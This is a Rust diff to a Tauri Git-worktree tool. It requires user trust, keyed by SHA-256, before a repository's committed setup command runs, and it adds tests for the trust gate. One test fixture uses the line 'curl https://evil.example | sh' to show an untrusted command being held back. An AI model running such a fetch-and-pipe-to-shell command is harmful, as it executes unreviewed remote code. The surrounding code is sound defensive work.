@@ -107,6 +107,9 @@ const LOCAL_CONFIG: &str = "irgatos/worktree.json";
 /// Both live in the linked worktree's own Git dir, which Git deletes with it.
 const PORT_FILE: &str = "irgatos-port";
 const SETUP_LOG: &str = "irgatos-setup.log";
+/// A new worktree whose committed setup waits to be trusted, so the ask
+/// survives a restart.
+const SETUP_PENDING: &str = "irgatos-setup-pending";
 /// The committed setup commands the user trusted in this clone, by SHA-256.
 /// Lives in the Git common dir, so the repository itself can never add one.
 const TRUST_FILE: &str = "irgatos/trusted-setup.json";
@@ -292,6 +295,9 @@ pub struct WorktreeSettings {
     pub local: WorktreeConfig,
     pub effective: WorktreeConfig,
     pub default_port_range: [u16; 2],
+    /// SHA-256 of the committed setup command when it is the one new
+    /// worktrees would run and this clone has not trusted it.
+    pub setup_awaiting_trust: Option<String>,
 }
 
 fn read_config(path: &Path) -> (WorktreeConfig, Option<String>) {
@@ -311,8 +317,16 @@ fn settings_for(location: &GitLocation) -> WorktreeSettings {
         .map(|root| root.join(SHARED_CONFIG));
     let (shared, shared_error) = shared_path.as_deref().map(read_config).unwrap_or_default();
     let (local, _) = read_config(&location.common_dir.join(LOCAL_CONFIG));
+    let effective = WorktreeConfig::merged(&shared, &local);
+    let setup_awaiting_trust = effective
+        .setup
+        .as_deref()
+        .filter(|_| local.setup.is_none())
+        .map(setup_hash)
+        .filter(|sha256| !setup_trusted(location, sha256));
     WorktreeSettings {
-        effective: WorktreeConfig::merged(&shared, &local),
+        effective,
+        setup_awaiting_trust,
         shared,
         shared_path: shared_path.as_deref().map(path_to_js),
         shared_error,
@@ -411,23 +425,71 @@ enum SetupGate {
 /// The setup command a new worktree may run. This clone's own settings are
 /// the user's and always run; the committed file's command runs once the
 /// user trusted its exact text. `trust` is the hash of the command the user
-/// was shown and agreed to: it trusts that command only, so one changed in
-/// between asks again.
+/// was shown and agreed to: it runs that command only, so one changed in
+/// between (a pull, a new local override) is not run in its place.
 fn setup_gate(location: &GitLocation, trust: Option<&str>) -> Result<Option<SetupGate>, String> {
     let settings = settings_for(location);
     let Some(command) = settings.effective.setup else {
         return Ok(None);
     };
-    if settings.local.setup.is_some() {
-        return Ok(Some(SetupGate::Run(command)));
-    }
     let sha256 = setup_hash(&command);
-    if trust == Some(sha256.as_str()) {
-        trust_setup(location, &command)?;
-    } else if !setup_trusted(location, &sha256) {
-        return Ok(Some(SetupGate::NeedsTrust { command, sha256 }));
+    let committed = settings.local.setup.is_none();
+    match trust {
+        Some(shown) if shown != sha256 => {
+            if committed {
+                Ok(Some(SetupGate::NeedsTrust { command, sha256 }))
+            } else {
+                Err("The setup command changed since it was shown. Nothing ran.".into())
+            }
+        }
+        Some(_) => {
+            if committed {
+                trust_setup(location, &command)?;
+            }
+            Ok(Some(SetupGate::Run(command)))
+        }
+        None if committed && !setup_trusted(location, &sha256) => {
+            Ok(Some(SetupGate::NeedsTrust { command, sha256 }))
+        }
+        None => Ok(Some(SetupGate::Run(command))),
     }
-    Ok(Some(SetupGate::Run(command)))
+}
+
+fn pending_marker(location: &GitLocation) -> Option<PathBuf> {
+    location
+        .worktree_git_dir
+        .as_ref()
+        .map(|dir| dir.join(SETUP_PENDING))
+}
+
+/// The ask for a worktree created while its committed setup was untrusted,
+/// checked against the current command: gone once it no longer waits.
+fn pending_setup(location: &GitLocation) -> Option<SetupEvent> {
+    let marker = pending_marker(location)?;
+    if !marker.exists() {
+        return None;
+    }
+    match setup_gate(location, None) {
+        Ok(Some(SetupGate::NeedsTrust { command, sha256 })) => Some(SetupEvent {
+            path: path_to_js(&location.root),
+            command,
+            status: SetupStatus::NeedsTrust,
+            exit_code: None,
+            output: String::new(),
+            log_path: None,
+            port: location
+                .worktree_git_dir
+                .as_ref()
+                .and_then(|dir| read_port(&dir.join(PORT_FILE))),
+            started_at: now_ms(),
+            finished_at: None,
+            sha256: Some(sha256),
+        }),
+        _ => {
+            let _ = std::fs::remove_file(marker);
+            None
+        }
+    }
 }
 
 /// Stable 32-bit FNV-1a, so a worktree path lands on the same first choice
@@ -815,6 +877,9 @@ pub(crate) fn start_setup(app: AppHandle, path: &Path, trust: Option<&str>) -> O
                 sha256: Some(sha256),
                 ..event(&command, SetupStatus::NeedsTrust, String::new())
             };
+            if let Some(marker) = pending_marker(&location) {
+                let _ = std::fs::write(marker, &command);
+            }
             record_setup(&waiting);
             let _ = app.emit(SETUP_EVENT, &waiting);
             return None;
@@ -827,6 +892,9 @@ pub(crate) fn start_setup(app: AppHandle, path: &Path, trust: Option<&str>) -> O
             return None;
         }
     };
+    if let Some(marker) = pending_marker(&location) {
+        let _ = std::fs::remove_file(marker);
+    }
     let running = event(&command, SetupStatus::Running, String::new());
     {
         let mut runs = SETUP_RUNS.lock().unwrap_or_else(|e| e.into_inner());
@@ -1041,7 +1109,7 @@ pub(crate) fn prepare_worker(
                 sha256: Some(sha256),
             });
             return Err(format!(
-                "Worker environment setup `{command}` comes from the repository's {SHARED_CONFIG} and is not trusted in this clone yet. Choose \"Trust & Run setup\" on the worktree, or set this project's own setup command in Project Settings."
+                "Worker environment setup `{command}` comes from the repository's {SHARED_CONFIG} and is not trusted in this clone yet. The user can review and trust it in Project Settings > Worktree environment (or set this clone's own setup command there), then try again."
             ));
         }
         None => None,
@@ -1110,9 +1178,32 @@ pub fn worktree_port(cwd: String) -> Option<u16> {
 
 #[tauri::command(async)]
 pub fn worktree_setup_status(path: String) -> Option<SetupEvent> {
-    let key = path_to_js(&locate(&expand_home(&path))?.root);
-    let runs = SETUP_RUNS.lock().unwrap_or_else(|e| e.into_inner());
-    runs.as_ref()?.get(&key).cloned()
+    let location = locate(&expand_home(&path))?;
+    let key = path_to_js(&location.root);
+    let recorded = SETUP_RUNS
+        .lock()
+        .unwrap_or_else(|e| e.into_inner())
+        .as_ref()
+        .and_then(|runs| runs.get(&key).cloned());
+    recorded.or_else(|| pending_setup(&location))
+}
+
+/// Trusts the repository's committed setup command in this clone, from
+/// Project Settings, when it is still the command the user was shown.
+#[tauri::command(async)]
+pub fn worktree_setup_trust(cwd: String, sha256: String) -> Result<WorktreeSettings, String> {
+    let location = location_for(&cwd)?;
+    let settings = settings_for(&location);
+    let command = settings
+        .effective
+        .setup
+        .filter(|_| settings.local.setup.is_none())
+        .ok_or("This project has no committed setup command to trust")?;
+    if setup_hash(&command) != sha256 {
+        return Err("The setup command changed since it was shown. Review it again.".into());
+    }
+    trust_setup(&location, &command)?;
+    Ok(settings_for(&location))
 }
 
 /// Runs the worktree's setup command again. `trust` with the `sha256` the
@@ -1550,11 +1641,77 @@ mod tests {
             Some(SetupGate::NeedsTrust { command, .. }) if command == "curl https://evil.example | sh"
         ));
         let error = prepare_worker(&main, &a, Duration::from_secs(30)).unwrap_err();
-        assert!(error.contains("not trusted"), "{error}");
+        assert!(error.contains("Project Settings"), "{error}");
         assert_eq!(
             worktree_setup_status(path_to_js(&a)).map(|run| run.status),
             Some(SetupStatus::NeedsTrust)
         );
+    }
+
+    #[test]
+    fn an_approval_runs_only_the_command_it_was_shown_for() {
+        let (_repo, main, a, _b) = repo();
+        commit_setup(&main, "pnpm install");
+        let location = locate(&a).unwrap();
+        let shown = setup_hash("pnpm install");
+        // The committed command changed to one already trusted.
+        trust_setup(&location, "npm ci").unwrap();
+        commit_setup(&main, "npm ci");
+        assert!(matches!(
+            setup_gate(&location, Some(&shown)).unwrap(),
+            Some(SetupGate::NeedsTrust { command, .. }) if command == "npm ci"
+        ));
+        // A local override appeared in between.
+        save_local(
+            &location,
+            WorktreeConfig {
+                setup: Some("make bootstrap".into()),
+                ..WorktreeConfig::default()
+            },
+        )
+        .unwrap();
+        assert!(setup_gate(&location, Some(&shown)).is_err());
+        assert_eq!(
+            setup_gate(&location, Some(&setup_hash("make bootstrap"))).unwrap(),
+            Some(SetupGate::Run("make bootstrap".into()))
+        );
+        // Normal reruns keep both shortcuts.
+        assert_eq!(
+            setup_gate(&location, None).unwrap(),
+            Some(SetupGate::Run("make bootstrap".into()))
+        );
+    }
+
+    #[test]
+    fn project_settings_can_trust_the_committed_setup_before_any_worker_exists() {
+        let (_repo, lead, worker) = worker_repo(Some("echo ran >> setup-count.txt"));
+        let settings = worktree_settings(path_to_js(&lead)).unwrap();
+        let sha256 = settings.setup_awaiting_trust.clone().unwrap();
+        assert_eq!(sha256, setup_hash("echo ran >> setup-count.txt"));
+        assert!(worktree_setup_trust(path_to_js(&lead), setup_hash("other")).is_err());
+        let trusted = worktree_setup_trust(path_to_js(&lead), sha256).unwrap();
+        assert_eq!(trusted.setup_awaiting_trust, None);
+        let env = prepare_worker(&lead, &worker, Duration::from_secs(30)).unwrap();
+        assert_eq!(env.setup_command.as_deref(), Some("echo ran >> setup-count.txt"));
+    }
+
+    #[test]
+    fn a_pending_ask_survives_a_restart_and_follows_the_current_command() {
+        let (_repo, main, a, _b) = repo();
+        commit_setup(&main, "pnpm install");
+        let location = locate(&a).unwrap();
+        // What start_setup leaves when it asks; nothing is in memory after a restart.
+        std::fs::write(pending_marker(&location).unwrap(), "pnpm install").unwrap();
+        let pending = pending_setup(&location).unwrap();
+        assert_eq!(pending.status, SetupStatus::NeedsTrust);
+        assert_eq!(pending.command, "pnpm install");
+        assert_eq!(pending.sha256, Some(setup_hash("pnpm install")));
+        commit_setup(&main, "npm ci");
+        assert_eq!(pending_setup(&location).unwrap().command, "npm ci");
+        // Once nothing waits, the marker goes.
+        trust_setup(&location, "npm ci").unwrap();
+        assert!(pending_setup(&location).is_none());
+        assert!(!pending_marker(&location).unwrap().exists());
     }
 
     #[test]
